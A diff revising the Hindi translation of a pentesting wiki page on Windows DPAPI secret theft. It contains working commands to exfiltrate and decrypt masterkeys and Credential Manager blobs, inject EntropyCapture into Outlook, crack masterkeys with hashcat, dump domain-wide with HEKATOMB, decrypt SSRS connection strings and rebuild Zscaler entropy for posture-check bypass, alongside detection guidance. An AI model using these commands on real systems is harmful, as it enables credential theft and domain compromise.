+### <span class="translation-source-anchor" id="offline-decryption-with-impacket-dpapipy"></span>Impacket dpapi.py से ऑफ़लाइन डिक्रिप्शन
 
-यदि आपके पास victim user का SID और password (या NT hash) है, तो आप Impacket के dpapi.py का उपयोग करके DPAPI masterkeys और Credential Manager blobs को पूरी तरह offline decrypt कर सकते हैं।<sup>[[10]](#references)[[11]](#references)</sup>
+यदि आपके पास पीड़ित उपयोगकर्ता का SID और पासवर्ड (या NT हैश) है, तो आप Impacket के dpapi.py का उपयोग करके DPAPI मास्टरकी और Credential Manager ब्लॉब पूरी तरह ऑफ़लाइन डिक्रिप्ट कर सकते हैं।<sup>[[10]](#references)[[11]](#references)</sup>
 
-- disk पर artefacts खोजें:
-  - Credential Manager blob(s): %APPDATA%\Microsoft\Credentials\<hex>
-  - Matching masterkey: %APPDATA%\Microsoft\Protect\<SID>\{GUID}
+- डिस्क पर मौजूद आर्टिफ़ैक्ट पहचानें:
+  - Credential Manager ब्लॉब: %APPDATA%\Microsoft\Credentials\<hex>
+  - मेल खाती मास्टरकी: %APPDATA%\Microsoft\Protect\<SID>\{GUID}
 
-- यदि file transfer tooling भरोसेमंद ढंग से काम नहीं कर रही है, तो host पर files को base64 में बदलें और output copy करें:
+- यदि फ़ाइल ट्रांसफ़र टूल ठीक से काम नहीं कर रहा है, तो होस्ट पर फ़ाइलों को base64 में बदलें और आउटपुट कॉपी करें:
 
 ```powershell
 # Base64-encode files for copy/paste exfil
@@ -348,7 +348,7 @@ SharpDPAPI.exe blob /target:C:\path\to\encrypted\file /unprotect
 [Convert]::ToBase64String([IO.File]::ReadAllBytes("$env:APPDATA\Microsoft\Protect\<SID>\556a2412-1275-4ccf-b721-e6a0b4f90407"))
 ```
 
-- user के SID और password/hash का उपयोग करके masterkey को Decrypt करें:
+- उपयोगकर्ता के SID और पासवर्ड/हैश से मास्टरकी डिक्रिप्ट करें:
 
 ```bash
 # Plaintext password
@@ -360,7 +360,7 @@ python3 dpapi.py masterkey -file 556a2412-1275-4ccf-b721-e6a0b4f90407 \
   -sid S-1-5-21-1111-2222-3333-1107 -key 0x<NTLM_HEX>
 ```
 
-- Credential blob को decrypt करने के लिए decrypted masterkey का उपयोग करें:
+- क्रेडेंशियल ब्लॉब डिक्रिप्ट करने के लिए डिक्रिप्ट की गई मास्टरकी का उपयोग करें:
 
 ```bash
 python3 dpapi.py credential -file C8D69EBE9A43E9DEBF6B5FBD48B521B9 -key 0x<MASTERKEY_HEX>
@@ -368,15 +368,15 @@ python3 dpapi.py credential -file C8D69EBE9A43E9DEBF6B5FBD48B521B9 -key 0x<MASTE
 # Username=<user> ; Password=<cleartext>
 ```
 
-यह workflow अक्सर Windows Credential Manager का उपयोग करने वाले apps द्वारा सेव किए गए domain credentials रिकवर करता है, जिनमें administrative accounts (जैसे, `*_adm`) भी शामिल हैं।
+यह तरीका अक्सर Windows Credential Manager का उपयोग करने वाले ऐप्स द्वारा सहेजे गए डोमेन क्रेडेंशियल प्राप्त कर लेता है, जिनमें प्रशासनिक खाते (उदा. `*_adm`) भी शामिल हैं।
 
 ---
 
-### वैकल्पिक Entropy ("Third-party entropy" को संभालना)
+### <span class="translation-source-anchor" id="handling-optional-entropy-third-party-entropy"></span>वैकल्पिक एंट्रॉपी ("तृतीय-पक्ष एंट्रॉपी") को संभालना
 
-कुछ applications `CryptProtectData` को एक अतिरिक्त **entropy** value देते हैं। इस value के बिना blob को decrypt नहीं किया जा सकता, भले ही सही masterkey ज्ञात हो। इसलिए, इस तरह सुरक्षित credentials को target करते समय entropy प्राप्त करना आवश्यक है (जैसे, Microsoft Outlook और कुछ VPN clients)।
+कुछ ऐप्लिकेशन `CryptProtectData` को एक अतिरिक्त **एंट्रॉपी** मान देते हैं। इस मान के बिना ब्लॉब डिक्रिप्ट नहीं किया जा सकता, भले ही सही मास्टरकी ज्ञात हो। इसलिए इस तरह सुरक्षित किए गए क्रेडेंशियल पर लक्ष्य साधते समय एंट्रॉपी प्राप्त करना आवश्यक है (उदा. Microsoft Outlook, कुछ VPN क्लाइंट)।
 
-[**EntropyCapture**](https://github.com/SpecterOps/EntropyCapture) (2022) एक user-mode DLL है, जो target process के भीतर DPAPI functions को hook करता है और दी गई किसी भी optional entropy को पारदर्शी रूप से record करता है। `outlook.exe` या `vpnclient.exe` जैसी processes के विरुद्ध **DLL-injection** mode में EntropyCapture चलाने से एक ऐसी file बनती है, जो हर entropy buffer को calling process और blob से map करती है। इस captured entropy को बाद में data decrypt करने के लिए **SharpDPAPI** (`/entropy:`) या **Mimikatz** (`/entropy:<file>`) में दिया जा सकता है।<sup>[[6]](#references)</sup>
+[**EntropyCapture**](https://github.com/SpecterOps/EntropyCapture) (2022) एक यूज़र-मोड DLL है, जो लक्ष्य प्रक्रिया के भीतर DPAPI फ़ंक्शनों पर हुक लगाती है और दी गई किसी भी वैकल्पिक एंट्रॉपी को पारदर्शी रूप से रिकॉर्ड करती है। `outlook.exe` या `vpnclient.exe` जैसी प्रक्रियाओं पर **DLL-इंजेक्शन** मोड में EntropyCapture चलाने से एक फ़ाइल बनती है, जो प्रत्येक एंट्रॉपी बफ़र को कॉल करने वाली प्रक्रिया और ब्लॉब से जोड़ती है। कैप्चर की गई एंट्रॉपी को बाद में डेटा डिक्रिप्ट करने के लिए **SharpDPAPI** (`/entropy:`) या **Mimikatz** (`/entropy:<file>`) को दिया जा सकता है।<sup>[[6]](#references)</sup>
 
 ```powershell
 # Inject EntropyCapture into the current user's Outlook
@@ -387,11 +387,11 @@ SharpDPAPI.exe blob /target:secret.cred /entropy:entropy.bin /ntlm:<hash>
 ```
 
 
-### Offline masterkeys की cracking (Hashcat & DPAPISnoop)
+### <span class="translation-source-anchor" id="cracking-masterkeys-offline-hashcat--dpapisnoop"></span>मास्टरकीज़ को ऑफ़लाइन क्रैक करना (Hashcat और DPAPISnoop)
 
-Microsoft ने Windows 10 v1607 (2016) से शुरू होने वाले **context 3** masterkey format को पेश किया। `hashcat` v6.2.6 (December 2023) में hash-modes **22100** (DPAPI masterkey v1 context ), **22101** (context 1) और **22102** (context 3) जोड़े गए, जिससे masterkey file से सीधे user passwords की GPU-accelerated cracking संभव हुई। इसलिए attackers target system से interact किए बिना word-list या brute-force attacks कर सकते हैं।<sup>[[7]](#references)</sup>
+Microsoft ने Windows 10 v1607 (2016) से **कॉन्टेक्स्ट 3** मास्टरकी फ़ॉर्मैट पेश किया। `hashcat` v6.2.6 (दिसंबर 2023) में हैश-मोड **22100** (DPAPI मास्टरकी v1 कॉन्टेक्स्ट ), **22101** (कॉन्टेक्स्ट 1) और **22102** (कॉन्टेक्स्ट 3) जोड़े गए, जिससे मास्टरकी फ़ाइल से सीधे GPU-त्वरित तरीके से उपयोगकर्ता पासवर्ड क्रैक किए जा सकते हैं। इसलिए हमलावर लक्ष्य सिस्टम से संपर्क किए बिना शब्द-सूची या ब्रूट-फोर्स हमले कर सकते हैं।<sup>[[7]](#references)</sup>
 
-`DPAPISnoop` (2024) इस प्रक्रिया को automate करता है:
+`DPAPISnoop` (2024) इस प्रक्रिया को स्वचालित करता है:
 
 ```bash
 # Parse a whole Protect folder, generate hashcat format and crack
@@ -399,25 +399,25 @@ DPAPISnoop.exe masterkey-parse C:\Users\bob\AppData\Roaming\Microsoft\Protect\<s
 hashcat -m 22102 bob.hc wordlist.txt -O -w4
 ```
 
-Tool Credential और Vault blobs को भी parse कर सकता है, उन्हें cracked keys से decrypt कर सकता है और cleartext passwords export कर सकता है।<sup>[[8]](#references)</sup>
+यह टूल Credential और Vault ब्लॉब भी पार्स कर सकता है, क्रैक की गई कुंजियों से उन्हें डिक्रिप्ट कर सकता है और सादे-पाठ पासवर्ड निर्यात कर सकता है।<sup>[[8]](#references)</sup>
 
 
-### दूसरी मशीन का डेटा एक्सेस करना
+### <span class="translation-source-anchor" id="access-other-machine-data"></span>अन्य मशीनों का डेटा एक्सेस करना
 
-**SharpDPAPI और SharpChrome** में, किसी remote machine का डेटा एक्सेस करने के लिए **`/server:HOST`** विकल्प निर्दिष्ट कर सकते हैं। बेशक, आपको उस मशीन को एक्सेस करने में सक्षम होना चाहिए और नीचे दिए गए उदाहरण में माना गया है कि **domain backup encryption key ज्ञात है**:
+**SharpDPAPI और SharpChrome** में किसी दूरस्थ मशीन का डेटा एक्सेस करने के लिए **`/server:HOST`** विकल्प निर्दिष्ट किया जा सकता है। बेशक, आपको उस मशीन तक पहुँचने में सक्षम होना चाहिए और नीचे दिए गए उदाहरण में यह माना गया है कि **डोमेन बैकअप एन्क्रिप्शन कुंजी ज्ञात है**:
 
 ```bash
 SharpDPAPI.exe triage /server:HOST /pvk:BASE64
 SharpChrome cookies /server:HOST /pvk:BASE64
 ```
 
-### SSRS report-server database connection
+### <span class="translation-source-anchor" id="ssrs-report-server-database-connection"></span>SSRS रिपोर्ट-सर्वर डेटाबेस कनेक्शन
 
-SQL Server Reporting Services (SSRS) होस्ट पर, `RSReportServer.config` में report-server database के लिए एन्क्रिप्टेड `<Dsn>` हो सकता है।<sup>[[15]](#references)</sup> SSRS इन connection settings को **local machine-level key** से सुरक्षित करता है; बाहरी report data sources के credentials इसके बजाय report-server database में उसकी symmetric key से एन्क्रिप्ट किए जाते हैं।<sup>[[14]](#references)</sup>
+SQL Server Reporting Services (SSRS) होस्ट पर, `RSReportServer.config` में रिपोर्ट-सर्वर डेटाबेस के लिए एन्क्रिप्ट किया गया `<Dsn>` हो सकता है।<sup>[[15]](#references)</sup> SSRS इन कनेक्शन सेटिंग्स को **स्थानीय मशीन-स्तरीय कुंजी** से सुरक्षित करता है; बाहरी रिपोर्ट डेटा स्रोतों के क्रेडेंशियल इसके बजाय रिपोर्ट-सर्वर डेटाबेस में उसकी सिमेट्रिक कुंजी से एन्क्रिप्ट किए जाते हैं।<sup>[[14]](#references)</sup>
 
-रिपोर्ट किए गए मामले में, attacker ने `Dsn` निकाला और उसके Base64-decoded bytes को `ProtectedData.Unprotect` और `LocalMachine` scope से decrypt करने की कोशिश की।<sup>[[13]](#references)</sup>
+बताए गए मामले में, हमलावर ने `Dsn` निकाला और उसके Base64-डिकोड किए गए बाइट्स को `ProtectedData.Unprotect` और `LocalMachine` स्कोप से डिक्रिप्ट करने का प्रयास किया।<sup>[[13]](#references)</sup>
 
-जिस मशीन पर इसे सुरक्षित किया गया था, उस पर SSRS configuration file की read access मिलने पर, वास्तविक instance path ढूँढें और value की जाँच करें। उदाहरण path SSRS 2017 और उसके बाद के संस्करणों के लिए है; machine-level protection के लिए SSRS service-account context की आवश्यकता नहीं होती।<sup>[[14]](#references)[[15]](#references)</sup>
+जिस मशीन ने SSRS कॉन्फ़िगरेशन फ़ाइल को सुरक्षित किया था, उस पर पढ़ने की पहुँच के साथ वास्तविक इंस्टेंस पथ ढूँढ़ें और मान की जाँच करें। उदाहरण पथ SSRS 2017 और उसके बाद के संस्करणों के लिए है; मशीन-स्तरीय सुरक्षा के लिए SSRS सेवा-खाता संदर्भ आवश्यक नहीं है।<sup>[[14]](#references)[[15]](#references)</sup>
 
 ```powershell
 $path = 'C:\Program Files\Microsoft SQL Server Reporting Services\SSRS\ReportServer\rsreportserver.config'
@@ -428,59 +428,59 @@ $plain = [Security.Cryptography.ProtectedData]::Unprotect($blob, $null, 'LocalMa
 [Text.Encoding]::UTF8.GetString($plain)
 ```
 
-एक खाली या अनुपस्थित `Dsn` इस method को decrypt करने के लिए कुछ नहीं देता।<sup>[[15]](#references)</sup> Decrypted connection string में ज़रूरी नहीं कि दोबारा इस्तेमाल किया जा सकने वाला password हो: SSRS अपने service account का उपयोग कर सकता है, या configured domain account में अलग-अलग `LogonUser`, `LogonDomain` और `LogonCred` settings हो सकती हैं।<sup>[[15]](#references)</sup> सिर्फ encrypted value को किसी दूसरी machine पर copy करने से उस machine को मूल host की protection key नहीं मिलती।<sup>[[14]](#references)</sup>
+खाली या अनुपस्थित `Dsn` से इस तरीके द्वारा डिक्रिप्ट करने के लिए कुछ नहीं मिलता।<sup>[[15]](#references)</sup> डिक्रिप्ट की गई कनेक्शन स्ट्रिंग में **ज़रूरी नहीं** कि दोबारा इस्तेमाल किया जा सकने वाला पासवर्ड हो: SSRS अपना सेवा खाता इस्तेमाल कर सकता है, या कॉन्फ़िगर किए गए डोमेन खाते में अलग-अलग `LogonUser`, `LogonDomain` और `LogonCred` सेटिंग्स हो सकती हैं।<sup>[[15]](#references)</sup> केवल एन्क्रिप्ट किए गए मान को दूसरी मशीन पर कॉपी करने से उस मशीन को मूल होस्ट की सुरक्षा कुंजी नहीं मिलती।<sup>[[14]](#references)</sup>
 
-SQL Server के अन्य access paths के लिए, [MSSQL pentesting](../../network-services-pentesting/pentesting-mssql-microsoft-sql-server/) देखें।
+SQL Server तक पहुँचने के अन्य तरीकों के लिए, [MSSQL पेनटेस्टिंग](../../network-services-pentesting/pentesting-mssql-microsoft-sql-server/) देखें।
 
-## अन्य tools
+## <span class="translation-source-anchor" id="other-tools"></span>अन्य टूल
 
 ### HEKATOMB
 
-[**HEKATOMB**](https://github.com/Processus-Thief/HEKATOMB) एक tool है जो LDAP directory से सभी users और computers निकालने तथा RPC के ज़रिए domain controller backup key निकालने की प्रक्रिया को automate करता है। इसके बाद script सभी computers के IP address resolve करती है और सभी computers पर smbclient चलाकर सभी users के DPAPI blobs प्राप्त करती है और domain backup key से सब कुछ decrypt करती है।
+[**HEKATOMB**](https://github.com/Processus-Thief/HEKATOMB) एक ऐसा टूल है जो LDAP डायरेक्टरी से सभी उपयोगकर्ताओं और कंप्यूटरों को निकालने तथा RPC के ज़रिए डोमेन कंट्रोलर बैकअप कुंजी निकालने की प्रक्रिया स्वचालित करता है। इसके बाद स्क्रिप्ट सभी कंप्यूटरों के IP पते ढूँढ़ेगी और सभी उपयोगकर्ताओं के DPAPI ब्लॉब प्राप्त करने तथा डोमेन बैकअप कुंजी से सब कुछ डिक्रिप्ट करने के लिए हर कंप्यूटर पर smbclient चलाएगी।
 
 `python3 hekatomb.py -hashes :ed0052e5a66b1c8e942cc9481a50d56 DOMAIN.local/administrator@10.0.0.1 -debug -dnstcp`
 
-LDAP से निकाली गई computers list की मदद से आप हर sub network ढूँढ सकते हैं, भले ही आपको उनके बारे में पहले से पता न हो!
+LDAP से निकाली गई कंप्यूटरों की सूची से आप हर सबनेटवर्क का पता लगा सकते हैं, भले ही आपको उनके बारे में पहले से जानकारी न हो !
 
 ### DonPAPI 2.x (2024-05)
 
-[**DonPAPI**](https://github.com/login-securite/DonPAPI) DPAPI से सुरक्षित secrets को अपने-आप dump कर सकता है। 2.x release में ये सुविधाएँ जोड़ी गईं:<sup>[[9]](#references)</sup>
+[**DonPAPI**](https://github.com/login-securite/DonPAPI) DPAPI से सुरक्षित रहस्यों को अपने आप डंप कर सकता है। 2.x रिलीज़ में ये सुविधाएँ जोड़ी गईं:<sup>[[9]](#references)</sup>
 
-* सैकड़ों hosts से blobs का parallel collection
-* **context 3** masterkeys की parsing और automatic Hashcat cracking integration
-* Chrome "App-Bound" encrypted cookies के लिए support (अगला section देखें)
-* बार-बार endpoints को poll करने और नए बनाए गए blobs में अंतर देखने के लिए नया **`--snapshot`** mode 
+* सैकड़ों होस्ट से ब्लॉब का समानांतर संग्रह
+* **context 3** मास्टरकीज़ का पार्सिंग और Hashcat क्रैकिंग का स्वचालित एकीकरण
+* Chrome के "App-Bound" एन्क्रिप्टेड कुकीज़ के लिए समर्थन (अगला अनुभाग देखें)
+* एंडपॉइंट को बार-बार पोल करने और नए बनाए गए ब्लॉब में अंतर देखने के लिए नया **`--snapshot`** मोड 
 
 ### DPAPISnoop
 
-[**DPAPISnoop**](https://github.com/Leftp/DPAPISnoop) masterkey/credential/vault files के लिए एक C# parser है, जो Hashcat/JtR formats में output दे सकता है और वैकल्पिक रूप से cracking अपने-आप चला सकता है। यह Windows 11 24H1 तक के machine और user masterkey formats को पूरी तरह support करता है।<sup>[[8]](#references)</sup>
+[**DPAPISnoop**](https://github.com/Leftp/DPAPISnoop) मास्टरकी/क्रेडेंशियल/वॉल्ट फ़ाइलों के लिए C# पार्सर है, जो Hashcat/JtR फ़ॉर्मैट में आउटपुट दे सकता है और वैकल्पिक रूप से क्रैकिंग को स्वचालित रूप से शुरू कर सकता है। यह Windows 11 24H1 तक के मशीन और उपयोगकर्ता मास्टरकी फ़ॉर्मैट का पूर्ण समर्थन करता है।<sup>[[8]](#references)</sup>
 
 
-## आम detections
+## <span class="translation-source-anchor" id="common-detections"></span>आम डिटेक्शन
 
-- `C:\Users\*\AppData\Roaming\Microsoft\Protect\*`, `C:\Users\*\AppData\Roaming\Microsoft\Credentials\*` और DPAPI से जुड़ी अन्य directories में files तक access।
-    - खासकर **C$** या **ADMIN$** जैसे network share से।
-- LSASS memory तक access करने या masterkeys dump करने के लिए **Mimikatz**, **SharpDPAPI** या इसी तरह के tooling का उपयोग।
-- Event **4662**: *किसी object पर operation किया गया* – इसे **`BCKUPKEY`** object तक access के साथ correlate किया जा सकता है।
-- जब कोई process *SeTrustedCredManAccessPrivilege* (Credential Manager) का अनुरोध करता है, तब Event **4673/4674**।
+- `C:\Users\*\AppData\Roaming\Microsoft\Protect\*`, `C:\Users\*\AppData\Roaming\Microsoft\Credentials\*` और अन्य DPAPI-संबंधित डायरेक्टरी में फ़ाइलों तक पहुँच।
+    - विशेष रूप से **C$** या **ADMIN$** जैसे नेटवर्क शेयर से।
+- LSASS मेमोरी तक पहुँचने या मास्टरकी डंप करने के लिए **Mimikatz**, **SharpDPAPI** या इसी तरह के टूल का उपयोग।
+- इवेंट **4662**: *किसी ऑब्जेक्ट पर ऑपरेशन किया गया* – इसे **`BCKUPKEY`** ऑब्जेक्ट तक पहुँच से सहसंबंधित किया जा सकता है।
+- इवेंट **4673/4674** , जब कोई प्रक्रिया *SeTrustedCredManAccessPrivilege* (क्रेडेंशियल मैनेजर) का अनुरोध करती है
 
 ---
-### 2023-2025 की vulnerabilities और ecosystem में बदलाव
+### <span class="translation-source-anchor" id="2023-2025-vulnerabilities--ecosystem-changes"></span>2023–2025 की कमजोरियाँ और इकोसिस्टम में बदलाव
 
-* **CVE-2023-36004 – Windows DPAPI Secure Channel Spoofing** (नवंबर 2023)। Network access वाला attacker किसी domain member को malicious DPAPI backup key प्राप्त करने के लिए धोखा दे सकता था, जिससे user masterkeys decrypt किए जा सकते थे। नवंबर 2023 cumulative update में patch जारी किया गया था – administrators को सुनिश्चित करना चाहिए कि DCs और workstations पूरी तरह patched हों।<sup>[[4]](#references)</sup>
-* **Chrome 127 “App-Bound” cookie encryption** (जुलाई 2024) ने पुरानी DPAPI-only protection की जगह एक अतिरिक्त key का उपयोग शुरू किया, जो user के **Credential Manager** में store होती है। अब cookies को offline decrypt करने के लिए DPAPI masterkey और **GCM-wrapped app-bound key** दोनों की ज़रूरत होती है। User context में चलने पर SharpChrome v2.3 और DonPAPI 2.x अतिरिक्त key को recover कर सकते हैं।<sup>[[5]](#references)</sup>
+* **CVE-2023-36004 – Windows DPAPI Secure Channel Spoofing** (नवंबर 2023)। नेटवर्क पहुँच वाला हमलावर किसी डोमेन सदस्य को दुर्भावनापूर्ण DPAPI बैकअप कुंजी प्राप्त करने के लिए बहका सकता था, जिससे उपयोगकर्ता मास्टरकी को डिक्रिप्ट करना संभव हो जाता। नवंबर 2023 के संचयी अपडेट में पैच किया गया – व्यवस्थापकों को सुनिश्चित करना चाहिए कि DC और वर्कस्टेशन पूरी तरह पैच किए गए हों।<sup>[[4]](#references)</sup>
+* **Chrome 127 की “App-Bound” कुकी एन्क्रिप्शन** (जुलाई 2024) ने पुराने केवल-DPAPI सुरक्षा तंत्र की जगह एक अतिरिक्त कुंजी का उपयोग किया, जो उपयोगकर्ता के **Credential Manager** में संग्रहित होती है। कुकीज़ को ऑफ़लाइन डिक्रिप्ट करने के लिए अब DPAPI मास्टरकी और **GCM-wrapped app-bound key**—दोनों की आवश्यकता होती है। SharpChrome v2.3 और DonPAPI 2.x, उपयोगकर्ता संदर्भ में चलाए जाने पर, अतिरिक्त कुंजी पुनर्प्राप्त कर सकते हैं।<sup>[[5]](#references)</sup>
 
 
-### Case Study: Zscaler Client Connector – SID से निकली Custom Entropy
+### <span class="translation-source-anchor" id="case-study-zscaler-client-connector--custom-entropy-derived-from-sid"></span>केस स्टडी: Zscaler Client Connector – SID से प्राप्त कस्टम एंट्रॉपी
 
-Zscaler Client Connector कई configuration files `C:\ProgramData\Zscaler` के अंतर्गत store करता है (जैसे `config.dat`, `users.dat`, `*.ztc`, `*.mtt`, `*.mtc`, `*.mtp`)। हर file **DPAPI (Machine scope)** से encrypted होती है, लेकिन vendor **custom entropy** देता है, जिसे disk पर store करने के बजाय *runtime पर calculate* किया जाता है।<sup>[[1]](#references)</sup>
+Zscaler Client Connector कई कॉन्फ़िगरेशन फ़ाइलें `C:\ProgramData\Zscaler` के अंतर्गत संग्रहित करता है (जैसे `config.dat`, `users.dat`, `*.ztc`, `*.mtt`, `*.mtc`, `*.mtp`)।  हर फ़ाइल **DPAPI (Machine scope)** से एन्क्रिप्ट की जाती है, लेकिन विक्रेता **कस्टम एंट्रॉपी** देता है, जिसकी *रनटाइम पर गणना की जाती है* , न कि उसे डिस्क पर संग्रहित किया जाता है।<sup>[[1]](#references)</sup>
 
-Entropy दो elements से फिर बनाई जाती है:
+एंट्रॉपी दो तत्वों से फिर से बनाई जाती है:
 
-1. `ZSACredentialProvider.dll` में embedded एक hard-coded secret।
-2. उस Windows account का **SID** जिससे configuration जुड़ी होती है।
+1. `ZSACredentialProvider.dll` के भीतर एम्बेड किया गया हार्ड-कोडेड सीक्रेट।
+2. उस Windows खाते का **SID** जिससे कॉन्फ़िगरेशन संबंधित है।
 
-DLL द्वारा implement किया गया algorithm इसके बराबर है:
+DLL में लागू एल्गोरिदम इसके समतुल्य है:
 
 ```csharp
 byte[] secret = Encoding.UTF8.GetBytes(HARDCODED_SECRET);
@@ -497,7 +497,7 @@ for (int i = 0; i < entropy.Length; i++)
     entropy[i] = (byte)(tmp[i] ^ tmp[i + entropy.Length]);
 ```
 
-क्योंकि secret एक ऐसी DLL में embedded है जिसे disk से पढ़ा जा सकता है, **SYSTEM अधिकारों वाला कोई भी local attacker किसी भी SID के लिए entropy फिर से generate कर सकता है** और blobs को offline decrypt कर सकता है:
+चूँकि रहस्य ऐसी DLL में अंतर्निहित है जिसे डिस्क से पढ़ा जा सकता है, **SYSTEM अधिकारों वाला कोई भी स्थानीय हमलावर किसी भी SID के लिए एन्ट्रॉपी दोबारा बना सकता है** और ब्लॉब को ऑफ़लाइन डिक्रिप्ट कर सकता है:
 
 ```csharp
 byte[] blob = File.ReadAllBytes(@"C:\ProgramData\Zscaler\<SID>++config.dat");
@@ -505,26 +505,26 @@ byte[] clear = ProtectedData.Unprotect(blob, RebuildEntropy(secret, sid), DataPr
 Console.WriteLine(Encoding.UTF8.GetString(clear));
 ```
 
-Decryption से पूरी JSON configuration मिलती है, जिसमें हर **device posture check** और उसका अपेक्षित मान शामिल होता है – client-side bypasses का प्रयास करते समय यह जानकारी बहुत उपयोगी होती है।
+डिक्रिप्शन से पूरा JSON कॉन्फ़िगरेशन प्राप्त होता है, जिसमें हर **डिवाइस की सुरक्षा-स्थिति जाँच** और उसका अपेक्षित मान शामिल है – यह जानकारी क्लाइंट-साइड बायपास का प्रयास करते समय बहुत उपयोगी होती है।
 
-> सुझाव: अन्य encrypted artefacts (`*.mtt`, `*.mtp`, `*.mtc`, `*.ztc`) DPAPI से **बिना** entropy (`16` zero bytes) के सुरक्षित किए जाते हैं। इसलिए SYSTEM privileges मिलने के बाद इन्हें सीधे `ProtectedData.Unprotect` से decrypt किया जा सकता है।
+> सुझाव: अन्य एन्क्रिप्टेड आर्टिफ़ैक्ट (`*.mtt`, `*.mtp`, `*.mtc`, `*.ztc`) DPAPI से **बिना** एन्ट्रॉपी के सुरक्षित हैं (`16` शून्य बाइट)। इसलिए SYSTEM विशेषाधिकार प्राप्त करने के बाद इन्हें सीधे `ProtectedData.Unprotect` से डिक्रिप्ट किया जा सकता है।
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [Synacktiv – क्या आपको अपने zero trust पर भरोसा करना चाहिए? Zscaler posture checks को bypass करना](https://www.synacktiv.com/en/publications/should-you-trust-your-zero-trust-bypassing-zscaler-posture-checks.html)
-- [2] [DPAPI Secrets. DPAPI में सुरक्षा विश्लेषण और data recovery](https://www.passcape.com/index.php?section=docsys&cmd=details&id=28#13)
-- [3] [Mimikatz और C++ से DPAPI Encrypted Secrets पढ़ना](https://www.ired.team/offensive-security/credential-access-and-credential-dumping/reading-dpapi-encrypted-secrets-with-mimikatz-and-c++#using-dpapis-to-encrypt-decrypt-data-in-c)
-- [4] [CVE-2023-36004 - Windows DPAPI (Data Protection Application Programming Interface) Spoofing Vulnerability](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2023-36004)
-- [5] [Windows पर Chrome cookies की सुरक्षा बेहतर करना](https://security.googleblog.com/2024/07/improving-security-of-chrome-cookies-on.html)
-- [6] [EntropyCapture: DPAPI Optional Entropy का सरल निष्कर्षण](https://specterops.io/blog/2022/05/18/entropycapture-simple-extraction-of-dpapi-optional-entropy/)
+- [1] [Synacktiv – क्या आपको अपने ज़ीरो ट्रस्ट पर भरोसा करना चाहिए? Zscaler की सुरक्षा-स्थिति जाँच को बायपास करना](https://www.synacktiv.com/en/publications/should-you-trust-your-zero-trust-bypassing-zscaler-posture-checks.html)
+- [2] [DPAPI रहस्य। DPAPI में सुरक्षा विश्लेषण और डेटा पुनर्प्राप्ति](https://www.passcape.com/index.php?section=docsys&cmd=details&id=28#13)
+- [3] [Mimikatz और C++ से DPAPI-एन्क्रिप्टेड रहस्यों को पढ़ना](https://www.ired.team/offensive-security/credential-access-and-credential-dumping/reading-dpapi-encrypted-secrets-with-mimikatz-and-c++#using-dpapis-to-encrypt-decrypt-data-in-c)
+- [4] [CVE-2023-36004 - Windows DPAPI (डेटा सुरक्षा अनुप्रयोग प्रोग्रामिंग इंटरफ़ेस) स्पूफ़िंग भेद्यता](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2023-36004)
+- [5] [Windows पर Chrome कुकीज़ की सुरक्षा बेहतर बनाना](https://security.googleblog.com/2024/07/improving-security-of-chrome-cookies-on.html)
+- [6] [EntropyCapture: DPAPI की वैकल्पिक एन्ट्रॉपी का सरल निष्कर्षण](https://specterops.io/blog/2022/05/18/entropycapture-simple-extraction-of-dpapi-optional-entropy/)
 - [7] [hashcat v6.2.6 रिलीज़ नोट्स](https://github.com/Hashcat/Hashcat/releases/tag/v6.2.6)
-- [8] [DPAPISnoop – GitHub repository](https://github.com/Leftp/DPAPISnoop)
-- [9] [DonPAPI 2.0.1 – PyPI project पेज](https://pypi.org/project/donpapi/2.0.0/)
+- [8] [DPAPISnoop – GitHub रिपॉज़िटरी](https://github.com/Leftp/DPAPISnoop)
+- [9] [DonPAPI 2.0.1 – PyPI प्रोजेक्ट पेज](https://pypi.org/project/donpapi/2.0.0/)
 - [10] [Impacket – dpapi.py](https://github.com/fortra/impacket)
-- [11] [HTB Puppy: AD ACL का दुरुपयोग, KeePassXC Argon2 cracking, और DC admin तक DPAPI decryption](https://0xdf.gitlab.io/2025/09/27/htb-puppy.html)
+- [11] [HTB Puppy: AD ACL का दुरुपयोग, KeePassXC Argon2 क्रैकिंग और DC एडमिन तक DPAPI डिक्रिप्शन](https://0xdf.gitlab.io/2025/09/27/htb-puppy.html)
 - [12] [GhostPack SharpDPAPI/SharpChrome – उपयोग और विकल्प](https://github.com/GhostPack/SharpDPAPI)
-- [13] [CyberStrikeAI वास्तविक हमलों में: संगठनों पर वास्तविक दुनिया के हमलों में AI का उपयोग](https://securelist.com/tr/cyberstrikeai-attacks/121715)
-- [14] [Microsoft Learn - Encrypted Report Server Data संग्रहीत करना](https://learn.microsoft.com/en-us/sql/reporting-services/install-windows/ssrs-encryption-keys-store-encrypted-report-server-data?view=sql-server-ver16)
-- [15] [Microsoft Learn - RSReportServer.config configuration file](https://learn.microsoft.com/en-us/sql/reporting-services/report-server/rsreportserver-config-configuration-file?view=sql-server-ver17)
+- [13] [CyberStrikeAI का वास्तविक दुनिया में इस्तेमाल: संगठनों पर वास्तविक हमलों में AI का उपयोग](https://securelist.com/tr/cyberstrikeai-attacks/121715)
+- [14] [Microsoft Learn - एन्क्रिप्टेड रिपोर्ट सर्वर डेटा संग्रहीत करना](https://learn.microsoft.com/en-us/sql/reporting-services/install-windows/ssrs-encryption-keys-store-encrypted-report-server-data?view=sql-server-ver16)
+- [15] [Microsoft Learn - RSReportServer.config कॉन्फ़िगरेशन फ़ाइल](https://learn.microsoft.com/en-us/sql/reporting-services/report-server/rsreportserver-config-configuration-file?view=sql-server-ver17)
 
 {{#include ../../banners/hacktricks-training.md}}
